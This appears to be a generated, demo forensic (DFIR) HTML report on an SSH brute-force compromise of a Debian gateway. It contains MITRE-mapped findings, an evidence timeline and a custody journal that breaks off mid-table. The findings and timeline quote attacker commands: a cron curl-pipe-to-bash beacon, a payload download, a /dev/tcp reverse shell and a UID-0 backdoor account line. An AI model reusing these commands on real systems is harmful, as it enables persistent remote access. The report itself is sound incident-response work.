@@ -1,0 +1,684 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>VESTARA Forensic Report &mdash; CASE-2026-CLO2-DEMO</title>
+  <style>
+    :root {
+      --bg: #0b0f17;
+      --panel: #131b2e;
+      --border: #263452;
+      --text: #e2e8f0;
+      --muted: #94a3b8;
+      --accent: #38bdf8;
+      --crit: #ef4444;
+      --high: #f59e0b;
+      --ok: #10b981;
+    }
+    body {
+      font-family: system-ui, -apple-system, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      margin: 0;
+      padding: 2rem;
+      line-height: 1.5;
+    }
+    h1, h2, h3 { color: #f8fafc; margin-top: 1.8rem; }
+    .header {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-left: 5px solid var(--accent);
+      padding: 1.25rem 1.5rem;
+      border-radius: 8px;
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(240px, 1fr));
+      gap: 1rem;
+      margin-top: 1rem;
+    }
+    .card {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 1rem 1.25rem;
+      margin-bottom: 1rem;
+    }
+    .badge {
+      display: inline-block;
+      padding: 0.15rem 0.55rem;
+      border-radius: 4px;
+      font-size: 0.78rem;
+      font-weight: 700;
+      margin-right: 0.5rem;
+    }
+    .badge.crit { background: rgba(239,68,68,0.2); color: #fca5a5; border: 1px solid var(--crit); }
+    .badge.high { background: rgba(245,158,11,0.2); color: #fcd34d; border: 1px solid var(--high); }
+    . badge.ok { background: rgba(16,185,129,0.2); color: #6ee7b7; border: 1px solid var(--ok); }
+    .mode-pill {
+      background: #1e293b;
+      border: 1px solid #475569;
+      padding: 0.1rem 0.45rem;
+      border-radius: 4px;
+      font-size: 0.78rem;
+      text-transform: uppercase;
+    }
+    .meta-tag { float: right; color: var(--muted); font-size: 0.85rem; }
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      background: var(--panel);
+      border: 1px solid var(--border);
+      font-size: 0.9rem;
+    }
+    th, td {
+      border: 1px solid var(--border);
+      padding: 0.55rem 0.75rem;
+      text-align: left;
+      vertical-align: top;
+    }
+    th { background: #1a2540; color: #cbd5e1; }
+    code { font-family: ui-monospace, SFMono-Regular, Consolas, monospace; font-size: 0.85em; color: #7dd3fc; }
+    .small { font-size: 0.85rem; color: var(--muted); }
+    .limitation { border-left: 4px solid var(--high); }
+  </style>
+</head>
+<body>
+  <div class="header">
+    <h1>VESTARA OS &mdash; Verifiable DFIR Case Report</h1>
+    <p><strong>Case ID:</strong> <code>CASE-2026-CLO2-DEMO</code> |
+       <strong>Title:</strong> Compromised Debian Gateway (prod-gateway-01) |
+       <strong>Examiner:</strong> Abdul Haadi |
+       <strong>Generated (UTC):</strong> <code>2026-11-15T17:38:32.021608Z</code></p>
+    <p class="small"><strong>Case Ed25519 Key ID:</strong> <code>7501c6d74ec9689a</code> |
+       <strong>Public Key:</strong> <code>61f075327ec9b3e3f1eda8fbb24bc980a1831eada0ec1ff4b5bfad60bf3c8b74</code></p>
+  </div>
+
+  <div class="grid">
+    <div class="card"><strong>Evidence Items:</strong> 1</div>
+    <div class="card"><strong>Collected Artefacts:</strong> 11</div>
+    <div class="card"><strong>Timeline Events:</strong> 17</div>
+    <div class="card"><strong>Correlated Findings:</strong> 8</div>
+    <div class="card"><strong>Custody Chain Verified:</strong> <code>True</code> (16 entries, 7 signed checkpoints)</div>
+  </div>
+
+  <h2>1. Correlated Findings &amp; MITRE ATT&amp;CK Provenance</h2>
+  
+            <div class="card finding">
+              <div class="finding-header">
+                <span class="badge high">HIGH</span>
+                <strong>VESTARA-RULE-001: SSH Brute-Force Followed by Successful Compromise</strong>
+                <span class="meta-tag">Mode: offline</span>
+              </div>
+              <p class="mitre"><strong>MITRE ATT&amp;CK:</strong> Initial Access / Credential Access (TA0001 / TA0006) &mdash; <code>T1110.001 (Password Guessing) -&gt; T1078 (Valid Accounts)</code></p>
+              <p>Source IP 198.51.100.77 generated 4 failed SSH login attempts before successfully authenticating as &#x27;sysadmin&#x27;.</p>
+              <p class="small">Window: <code>2026-04-15T08:10:02Z</code> &rarr; <code>2026-04-15T08:10:16Z</code> | Events: <code>EVT-27664b72d5bc, EVT-868e9eee7d71, EVT-bed08cef6c3b, EVT-96a6f6bc7df7, EVT-520e37b2b431</code></p>
+              <details>
+                <summary>Cryptographic Provenance (1 artefact(s))</summary>
+                <ul><li><code>ART-disk-image-offline-auth-log</code> [offline] SHA-256: <code>e7df6ccd43612b6bf2c1e1599ac0c2023dd7e4f62bc87e8932833c2b3e76baac</code></li></ul>
+              </details>
+            </div>
+            
+            <div class="card finding">
+              <div class="finding-header">
+                <span class="badge crit">CRITICAL</span>
+                <strong>VESTARA-RULE-008: Multi-Stage Linux Intrusion Chain (Access -&gt; Escalation -&gt; Persistence)</strong>
+                <span class="meta-tag">Mode: live, offline</span>
+              </div>
+              <p class="mitre"><strong>MITRE ATT&amp;CK:</strong> Multi-Stage Kill Chain (TA0001 -&gt; TA0004 -&gt; TA0003) &mdash; <code>T1110 -&gt; T1548.003 -&gt; T1053.003 / T1098.004 / T1136.001</code></p>
+              <p>Correlated 7 distinct attack stages (VESTARA-RULE-001, VESTARA-RULE-002, VESTARA-RULE-003, VESTARA-RULE-004, VESTARA-RULE-005, VESTARA-RULE-006, VESTARA-RULE-007) across 7 verified forensic artefacts.</p>
+              <p class="small">Window: <code>2026-04-15T08:10:02Z</code> &rarr; <code>2026-11-15T17:38:31.867652Z</code> | Events: <code>EVT-27664b72d5bc, EVT-868e9eee7d71, EVT-bed08cef6c3b, EVT-96a6f6bc7df7, EVT-520e37b2b431, EVT-cc96b6b4fb3b, EVT-e260270fe5ef, EVT-ba5f90733072, EVT-f0b47b3ad5bb, EVT-76cc9b69095f, EVT-862e019e8776, EVT-32731293cc04, EVT-79e77f6c2091, EVT-9ab51022815b, EVT-b8cd0d1bdc60, EVT-8a45c7004f25, EVT-b9f024f9c0b4</code></p>
+              <details>
+                <summary>Cryptographic Provenance (7 artefact(s))</summary>
+                <ul><li><code>ART-disk-image-offline-auth-log</code> [offline] SHA-256: <code>e7df6ccd43612b6bf2c1e1599ac0c2023dd7e4f62bc87e8932833c2b3e76baac</code></li><li><code>ART-disk-image-offline-passwd-accounts</code> [offline] SHA-256: <code>aa2bc929a7b7f45a811b887f0fc6beee04776ce3eb5fabdd1815177a7a6db034</code></li><li><code>ART-disk-image-offline-cron-persistence</code> [offline] SHA-256: <code>5354dee235355ecf046fda31db9ebebdf51518ac4360b46effecdbdb81f9cc6c</code></li><li><code>ART-disk-image-offline-root-ssh-keys</code> [offline] SHA-256: <code>193169bae5ecd179161bd6bbd6c0b66d71791ca0a221ca4198f9ff72355dfae4</code></li><li><code>ART-disk-image-offline-root-bash-history</code> [offline] SHA-256: <code>fc65324609f1b0781d2f06d7290c5777d55be746cf481b1cbad74b7500155912</code></li><li><code>ART-linux-compromise-live-running-processes</code> [live] SHA-256: <code>076fe4952289e8abfab1d825cf34232df1a22d841f0f964bf5adb1af882ad485</code></li><li><code>ART-linux-compromise-live-network-sockets</code> [live] SHA-256: <code>24c46e98d0380a12ddde8d4cf052677e0eff24f2c24e0228d1b70e9a0d98c30e</code></li></ul>
+              </details>
+            </div>
+            
+            <div class="card finding">
+              <div class="finding-header">
+                <span class="badge high">HIGH</span>
+                <strong>VESTARA-RULE-002: Suspicious Sudo Privilege Escalation</strong>
+                <span class="meta-tag">Mode: offline</span>
+              </div>
+              <p class="mitre"><strong>MITRE ATT&amp;CK:</strong> Privilege Escalation (TA0004) &mdash; <code>T1548.003 (Abuse Elevation Control Mechanism: Sudo)</code></p>
+              <p>Detected 3 sudo command(s) touching sensitive persistence or privilege paths: /usr/bin/tee -a /etc/passwd; /usr/bin/cp /tmp/.key /root/.ssh/authorized_keys; /usr/bin/tee /etc/cron.d/sys-healthcheck</p>
+              <p class="small">Window: <code>2026-04-15T08:11:04Z</code> &rarr; <code>2026-04-15T08:12:19Z</code> | Events: <code>EVT-cc96b6b4fb3b, EVT-e260270fe5ef, EVT-ba5f90733072</code></p>
+              <details>
+                <summary>Cryptographic Provenance (1 artefact(s))</summary>
+                <ul><li><code>ART-disk-image-offline-auth-log</code> [offline] SHA-256: <code>e7df6ccd43612b6bf2c1e1599ac0c2023dd7e4f62bc87e8932833c2b3e76baac</code></li></ul>
+              </details>
+            </div>
+            
+            <div class="card finding">
+              <div class="finding-header">
+                <span class="badge crit">CRITICAL</span>
+                <strong>VESTARA-RULE-003: Unauthorized UID-0 Backdoor Account</strong>
+                <span class="meta-tag">Mode: offline</span>
+              </div>
+              <p class="mitre"><strong>MITRE ATT&amp;CK:</strong> Persistence / Privilege Escalation (TA0003 / TA0004) &mdash; <code>T1136.001 (Create Account: Local Account)</code></p>
+              <p>Non-root account(s) configured with UID 0 (root privileges) in /etc/passwd: svcbackup</p>
+              <p class="small">Window: <code>2026-11-15T17:38:31.820526Z</code> &rarr; <code>2026-11-15T17:38:31.820526Z</code> | Events: <code>EVT-f0b47b3ad5bb</code></p>
+              <details>
+                <summary>Cryptographic Provenance (1 artefact(s))</summary>
+                <ul><li><code>ART-disk-image-offline-passwd-accounts</code> [offline] SHA-256: <code>aa2bc929a7b7f45a811b887f0fc6beee04776ce3eb5fabdd1815177a7a6db034</code></li></ul>
+              </details>
+            </div>
+            
+            <div class="card finding">
+              <div class="finding-header">
+                <span class="badge crit">CRITICAL</span>
+                <strong>VESTARA-RULE-004: Suspicious Cron Scheduled Task Persistence</strong>
+                <span class="meta-tag">Mode: offline</span>
+              </div>
+              <p class="mitre"><strong>MITRE ATT&amp;CK:</strong> Persistence / Execution (TA0003 / TA0002) &mdash; <code>T1053.003 (Scheduled Task/Job: Cron)</code></p>
+              <p>Detected 2 cron persistence entry/entries with suspicious indicators: 17 * * * * root cd / &amp;&amp; run-parts --report /etc/cron.hourly; */5 * * * * root /bin/bash -c &#x27;curl -fsSL http://198.51.100.77:8080/beacon.sh | /bin/bash&#x27;</p>
+              <p class="small">Window: <code>2026-11-15T17:38:31.842002Z</code> &rarr; <code>2026-11-15T17:38:31.842002Z</code> | Events: <code>EVT-76cc9b69095f, EVT-862e019e8776</code></p>
+              <details>
+                <summary>Cryptographic Provenance (1 artefact(s))</summary>
+                <ul><li><code>ART-disk-image-offline-cron-persistence</code> [offline] SHA-256: <code>5354dee235355ecf046fda31db9ebebdf51518ac4360b46effecdbdb81f9cc6c</code></li></ul>
+              </details>
+            </div>
+            
+            <div class="card finding">
+              <div class="finding-header">
+                <span class="badge high">HIGH</span>
+                <strong>VESTARA-RULE-005: SSH Authorized Keys Persistence Entry</strong>
+                <span class="meta-tag">Mode: offline</span>
+              </div>
+              <p class="mitre"><strong>MITRE ATT&amp;CK:</strong> Persistence (TA0003) &mdash; <code>T1098.004 (Account Manipulation: SSH Authorized Keys)</code></p>
+              <p>Detected 1 SSH public key entry/entries in root-ssh-keys.</p>
+              <p class="small">Window: <code>2026-11-15T17:38:31.845996Z</code> &rarr; <code>2026-11-15T17:38:31.845996Z</code> | Events: <code>EVT-32731293cc04</code></p>
+              <details>
+                <summary>Cryptographic Provenance (1 artefact(s))</summary>
+                <ul><li><code>ART-disk-image-offline-root-ssh-keys</code> [offline] SHA-256: <code>193169bae5ecd179161bd6bbd6c0b66d71791ca0a221ca4198f9ff72355dfae4</code></li></ul>
+              </details>
+            </div>
+            
+            <div class="card finding">
+              <div class="finding-header">
+                <span class="badge high">HIGH</span>
+                <strong>VESTARA-RULE-006: Post-Exploitation Commands in Shell History</strong>
+                <span class="meta-tag">Mode: offline</span>
+              </div>
+              <p class="mitre"><strong>MITRE ATT&amp;CK:</strong> Execution / Defense Evasion (TA0002 / TA0005) &mdash; <code>T1059.004 (Command and Scripting Interpreter: Unix Shell)</code></p>
+              <p>Detected 3 post-exploitation command(s) in user shell history.</p>
+              <p class="small">Window: <code>2026-11-15T17:38:31.849555Z</code> &rarr; <code>2026-11-15T17:38:31.849555Z</code> | Events: <code>EVT-79e77f6c2091, EVT-9ab51022815b, EVT-b8cd0d1bdc60</code></p>
+              <details>
+                <summary>Cryptographic Provenance (1 artefact(s))</summary>
+                <ul><li><code>ART-disk-image-offline-root-bash-history</code> [offline] SHA-256: <code>fc65324609f1b0781d2f06d7290c5777d55be746cf481b1cbad74b7500155912</code></li></ul>
+              </details>
+            </div>
+            
+            <div class="card finding">
+              <div class="finding-header">
+                <span class="badge crit">CRITICAL</span>
+                <strong>VESTARA-RULE-007: Volatile Live Process or Network Backdoor Activity</strong>
+                <span class="meta-tag">Mode: live</span>
+              </div>
+              <p class="mitre"><strong>MITRE ATT&amp;CK:</strong> Command and Control / Execution (TA0011 / TA0002) &mdash; <code>T1071 (Application Layer Protocol) / T1059.004 (Unix Shell)</code></p>
+              <p>Live-host SSH triage captured 2 active suspicious process/socket indicator(s).</p>
+              <p class="small">Window: <code>2026-11-15T17:38:31.864763Z</code> &rarr; <code>2026-11-15T17:38:31.867652Z</code> | Events: <code>EVT-8a45c7004f25, EVT-b9f024f9c0b4</code></p>
+              <details>
+                <summary>Cryptographic Provenance (2 artefact(s))</summary>
+                <ul><li><code>ART-linux-compromise-live-running-processes</code> [live] SHA-256: <code>076fe4952289e8abfab1d825cf34232df1a22d841f0f964bf5adb1af882ad485</code></li><li><code>ART-linux-compromise-live-network-sockets</code> [live] SHA-256: <code>24c46e98d0380a12ddde8d4cf052677e0eff24f2c24e0228d1b70e9a0d98c30e</code></li></ul>
+              </details>
+            </div>
+            
+
+  <h2>2. Acquired Disk Evidence</h2>
+  <table>
+    <thead>
+      <tr>
+        <th>Evidence ID</th><th>Label</th><th>Mode</th><th>Kernel Protection</th>
+        <th>Bytes</th><th>Cryptographic Hashes</th><th>Status</th>
+      </tr>
+    </thead>
+    <tbody>
+        <tr>
+          <td><code>EV-DISK-001</code></td>
+          <td>Gateway Root Disk Image</td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>FILE_IMAGE_SOURCE</code></td>
+          <td>33792</td>
+          <td><code>6b816509e8a8db5a844dba9f...</code><br><small>BLAKE2b: <code>c71a3de975d8eff0baea1a85...</code></small></td>
+          <td><strong>VERIFIED_OK</strong></td>
+        </tr>
+        </tbody>
+  </table>
+
+  <h2>3. Collected Playbook Artefacts (Offline vs. Live Separation)</h2>
+  <table>
+    <thead>
+      <tr>
+        <th>Artifact ID</th><th>Playbook / Step</th><th>Mode</th>
+        <th>Source Origin</th><th>Size</th><th>SHA-256</th>
+      </tr>
+    </thead>
+    <tbody>
+        <tr>
+          <td><code>ART-disk-image-offline-passwd-accounts</code></td>
+          <td>disk-image-offline / <code>passwd-accounts</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>offline:/etc/passwd</code></td>
+          <td>258 B</td>
+          <td><code>aa2bc929a7b7f45a811b887f0fc6beee04776ce3eb5fabdd1815177a7a6db034</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-disk-image-offline-auth-log</code></td>
+          <td>disk-image-offline / <code>auth-log</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>offline:/var/log/auth.log</code></td>
+          <td>1020 B</td>
+          <td><code>e7df6ccd43612b6bf2c1e1599ac0c2023dd7e4f62bc87e8932833c2b3e76baac</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-disk-image-offline-cron-persistence</code></td>
+          <td>disk-image-offline / <code>cron-persistence</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>offline:/etc/crontab</code></td>
+          <td>272 B</td>
+          <td><code>5354dee235355ecf046fda31db9ebebdf51518ac4360b46effecdbdb81f9cc6c</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-disk-image-offline-root-ssh-keys</code></td>
+          <td>disk-image-offline / <code>root-ssh-keys</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>offline:/root/.ssh/authorized_keys</code></td>
+          <td>132 B</td>
+          <td><code>193169bae5ecd179161bd6bbd6c0b66d71791ca0a221ca4198f9ff72355dfae4</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-disk-image-offline-root-bash-history</code></td>
+          <td>disk-image-offline / <code>root-bash-history</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>offline:/root/.bash_history</code></td>
+          <td>233 B</td>
+          <td><code>fc65324609f1b0781d2f06d7290c5777d55be746cf481b1cbad74b7500155912</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-linux-compromise-live-running-processes</code></td>
+          <td>linux-compromise-live / <code>running-processes</code></td>
+          <td><span class="mode-pill">live</span></td>
+          <td><code>live_ssh://root@10.0.2.15:22/live_processes</code></td>
+          <td>106 B</td>
+          <td><code>076fe4952289e8abfab1d825cf34232df1a22d841f0f964bf5adb1af882ad485</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-linux-compromise-live-logged-in-users</code></td>
+          <td>linux-compromise-live / <code>logged-in-users</code></td>
+          <td><span class="mode-pill">live</span></td>
+          <td><code>live_ssh://root@10.0.2.15:22/live_logged_in_users</code></td>
+          <td>0 B</td>
+          <td><code>e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-linux-compromise-live-network-sockets</code></td>
+          <td>linux-compromise-live / <code>network-sockets</code></td>
+          <td><span class="mode-pill">live</span></td>
+          <td><code>live_ssh://root@10.0.2.15:22/live_network_sockets</code></td>
+          <td>63 B</td>
+          <td><code>24c46e98d0380a12ddde8d4cf052677e0eff24f2c24e0228d1b70e9a0d98c30e</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-linux-compromise-live-live-auth-log</code></td>
+          <td>linux-compromise-live / <code>live-auth-log</code></td>
+          <td><span class="mode-pill">live</span></td>
+          <td><code>live_ssh://root@10.0.2.15:22/live_auth_log</code></td>
+          <td>0 B</td>
+          <td><code>e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-linux-compromise-live-live-cron</code></td>
+          <td>linux-compromise-live / <code>live-cron</code></td>
+          <td><span class="mode-pill">live</span></td>
+          <td><code>live_ssh://root@10.0.2.15:22/live_cron</code></td>
+          <td>0 B</td>
+          <td><code>e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>ART-linux-compromise-live-live-ssh-keys</code></td>
+          <td>linux-compromise-live / <code>live-ssh-keys</code></td>
+          <td><span class="mode-pill">live</span></td>
+          <td><code>live_ssh://root@10.0.2.15:22/live_ssh_keys</code></td>
+          <td>0 B</td>
+          <td><code>e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855</code></td>
+        </tr>
+        </tbody>
+  </table>
+
+  <h2>4. Normalized UTC Timeline</h2>
+  <table>
+    <thead>
+      <tr>
+        <th>UTC Timestamp</th><th>Mode</th><th>Event Type</th>
+        <th>Actor</th><th>Summary</th><th>Provenance Artifact</th>
+      </tr>
+    </thead>
+    <tbody>
+        <tr>
+          <td><code>2026-04-15T08:10:02Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SSH_AUTH_FAILURE</code></td>
+          <td><code>198.51.100.77</code></td>
+          <td>Failed SSH password login for user &#x27;admin&#x27; from 198.51.100.77:51230</td>
+          <td><code>ART-disk-image-offline-auth-log</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-04-15T08:10:05Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SSH_AUTH_FAILURE</code></td>
+          <td><code>198.51.100.77</code></td>
+          <td>Failed SSH password login for user &#x27;root&#x27; from 198.51.100.77:51234</td>
+          <td><code>ART-disk-image-offline-auth-log</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-04-15T08:10:09Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SSH_AUTH_FAILURE</code></td>
+          <td><code>198.51.100.77</code></td>
+          <td>Failed SSH password login for user &#x27;sysadmin&#x27; from 198.51.100.77:51238</td>
+          <td><code>ART-disk-image-offline-auth-log</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-04-15T08:10:12Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SSH_AUTH_FAILURE</code></td>
+          <td><code>198.51.100.77</code></td>
+          <td>Failed SSH password login for user &#x27;sysadmin&#x27; from 198.51.100.77:51242</td>
+          <td><code>ART-disk-image-offline-auth-log</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-04-15T08:10:16Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SSH_AUTH_SUCCESS</code></td>
+          <td><code>198.51.100.77</code></td>
+          <td>Accepted SSH password login for user &#x27;sysadmin&#x27; from 198.51.100.77:51249</td>
+          <td><code>ART-disk-image-offline-auth-log</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-04-15T08:11:04Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SUDO_COMMAND</code></td>
+          <td><code>sysadmin</code></td>
+          <td>sudo execution by &#x27;sysadmin&#x27; as &#x27;root&#x27;: /usr/bin/tee -a /etc/passwd</td>
+          <td><code>ART-disk-image-offline-auth-log</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-04-15T08:11:42Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SUDO_COMMAND</code></td>
+          <td><code>sysadmin</code></td>
+          <td>sudo execution by &#x27;sysadmin&#x27; as &#x27;root&#x27;: /usr/bin/cp /tmp/.key /root/.ssh/authorized_keys</td>
+          <td><code>ART-disk-image-offline-auth-log</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-04-15T08:12:19Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SUDO_COMMAND</code></td>
+          <td><code>sysadmin</code></td>
+          <td>sudo execution by &#x27;sysadmin&#x27; as &#x27;root&#x27;: /usr/bin/tee /etc/cron.d/sys-healthcheck</td>
+          <td><code>ART-disk-image-offline-auth-log</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-11-15T17:38:31.820526Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>UID0_BACKDOOR_ACCOUNT</code></td>
+          <td><code>system</code></td>
+          <td>Unauthorized UID 0 account &#x27;svcbackup&#x27; (home=/root, shell=/bin/bash) in /etc/passwd</td>
+          <td><code>ART-disk-image-offline-passwd-accounts</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-11-15T17:38:31.842002Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>CRON_JOB_ENTRY</code></td>
+          <td><code>cron-persistence</code></td>
+          <td>Cron job in cron-persistence: 17 * * * * root cd / &amp;&amp; run-parts --report /etc/cron.hourly</td>
+          <td><code>ART-disk-image-offline-cron-persistence</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-11-15T17:38:31.842002Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>CRON_JOB_ENTRY</code></td>
+          <td><code>cron-persistence</code></td>
+          <td>Cron job in cron-persistence: */5 * * * * root /bin/bash -c &#x27;curl -fsSL http://198.51.100.77:8080/beacon.sh | /bin/bash&#x27;</td>
+          <td><code>ART-disk-image-offline-cron-persistence</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-11-15T17:38:31.845996Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SSH_AUTHORIZED_KEY</code></td>
+          <td><code>root-ssh-keys</code></td>
+          <td>SSH authorized_keys entry in root-ssh-keys: command=&quot;/bin/bash -c /tmp/.stage2&quot; ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAtkrBackdoorKeyForForen</td>
+          <td><code>ART-disk-image-offline-root-ssh-keys</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-11-15T17:38:31.849555Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SHELL_HISTORY_CMD</code></td>
+          <td><code>root-bash-history</code></td>
+          <td>Suspicious shell history command in root-bash-history: curl -fsSL http://198.51.100.77:8080/stage2 -o /tmp/.stage2 &amp;&amp; chmod +x /tmp/.stage2</td>
+          <td><code>ART-disk-image-offline-root-bash-history</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-11-15T17:38:31.849555Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SHELL_HISTORY_CMD</code></td>
+          <td><code>root-bash-history</code></td>
+          <td>Suspicious shell history command in root-bash-history: echo &#x27;svcbackup:x:0:0:System Backup Helper:/root:/bin/bash&#x27; | sudo tee -a /etc/passwd</td>
+          <td><code>ART-disk-image-offline-root-bash-history</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-11-15T17:38:31.849555Z</code></td>
+          <td><span class="mode-pill">offline</span></td>
+          <td><code>SHELL_HISTORY_CMD</code></td>
+          <td><code>root-bash-history</code></td>
+          <td>Suspicious shell history command in root-bash-history: sudo cp /tmp/.key /root/.ssh/authorized_keys</td>
+          <td><code>ART-disk-image-offline-root-bash-history</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-11-15T17:38:31.864763Z</code></td>
+          <td><span class="mode-pill">live</span></td>
+          <td><code>LIVE_PROCESS</code></td>
+          <td><code>live-process-table</code></td>
+          <td>Suspicious live process detected: root 4112 0.1 0.2 12000 3200 ? S 08:13 0:00 /bin/bash -c /bin/bash -i &gt;&amp; /dev/tcp/198.51.100.77/4444 0&gt;&amp;1</td>
+          <td><code>ART-linux-compromise-live-running-processes</code></td>
+        </tr>
+        
+        <tr>
+          <td><code>2026-11-15T17:38:31.867652Z</code></td>
+          <td><span class="mode-pill">live</span></td>
+          <td><code>LIVE_SOCKET</code></td>
+          <td><code>live-socket-table</code></td>
+          <td>Suspicious live network socket: tcp ESTAB 0 0 10.0.2.15:49222 198.51.100.77:4444 bash,pid=4112</td>
+          <td><code>ART-linux-compromise-live-network-sockets</code></td>
+        </tr>
+        </tbody>
+  </table>
+
+  <h2>5. Hash-Linked Chain-of-Custody Journal</h2>
+  <table>
+    <thead>
+      <tr>
+        <th>Seq</th><th>UTC Timestamp</th><th>Actor</th>
+        <th>Action</th><th>Prev Hash</th><th>Entry Hash</th>
+      </tr>
+    </thead>
+    <tbody>
+        <tr>
+          <td>1</td>
+          <td><code>2026-11-15T17:38:31.689485Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>CASE_INIT</code></td>
+          <td><code>0000000000000000...</code></td>
+          <td><code>d65615f9a84b06ef...</code></td>
+        </tr>
+        
+        <tr>
+          <td>2</td>
+          <td><code>2026-11-15T17:38:31.757414Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>EVIDENCE_ACQUIRED</code></td>
+          <td><code>d65615f9a84b06ef...</code></td>
+          <td><code>adb6a91710558509...</code></td>
+        </tr>
+        
+        <tr>
+          <td>3</td>
+          <td><code>2026-11-15T17:38:31.796573Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>EVIDENCE_VERIFY_PASS</code></td>
+          <td><code>adb6a91710558509...</code></td>
+          <td><code>188da911d5483b86...</code></td>
+        </tr>
+        
+        <tr>
+          <td>4</td>
+          <td><code>2026-11-15T17:38:31.820526Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>188da911d5483b86...</code></td>
+          <td><code>b87cd83ee1236ba7...</code></td>
+        </tr>
+        
+        <tr>
+          <td>5</td>
+          <td><code>2026-11-15T17:38:31.826476Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>b87cd83ee1236ba7...</code></td>
+          <td><code>03441a0f8a0fa707...</code></td>
+        </tr>
+        
+        <tr>
+          <td>6</td>
+          <td><code>2026-11-15T17:38:31.842002Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>03441a0f8a0fa707...</code></td>
+          <td><code>fad8e537e60cec79...</code></td>
+        </tr>
+        
+        <tr>
+          <td>7</td>
+          <td><code>2026-11-15T17:38:31.845996Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>fad8e537e60cec79...</code></td>
+          <td><code>e0cc17451ace5e55...</code></td>
+        </tr>
+        
+        <tr>
+          <td>8</td>
+          <td><code>2026-11-15T17:38:31.849555Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>e0cc17451ace5e55...</code></td>
+          <td><code>cef71b397ea9a713...</code></td>
+        </tr>
+        
+        <tr>
+          <td>9</td>
+          <td><code>2026-11-15T17:38:31.864763Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>cef71b397ea9a713...</code></td>
+          <td><code>9bdac76b9002b729...</code></td>
+        </tr>
+        
+        <tr>
+          <td>10</td>
+          <td><code>2026-11-15T17:38:31.867652Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>9bdac76b9002b729...</code></td>
+          <td><code>38d1a57f05b27bfe...</code></td>
+        </tr>
+        
+        <tr>
+          <td>11</td>
+          <td><code>2026-11-15T17:38:31.867652Z</code></td>
+          <td>Abdul Haadi</td>
+          <td><code>ARTIFACT_COLLECTED</code></td>
+          <td><code>38d1a57f05b27bfe...</code></td>
+          <td><code>a27f0f4cd5c68af9...</code></td>
+        </tr>
+        
+        <tr>
+          <td>12</td>
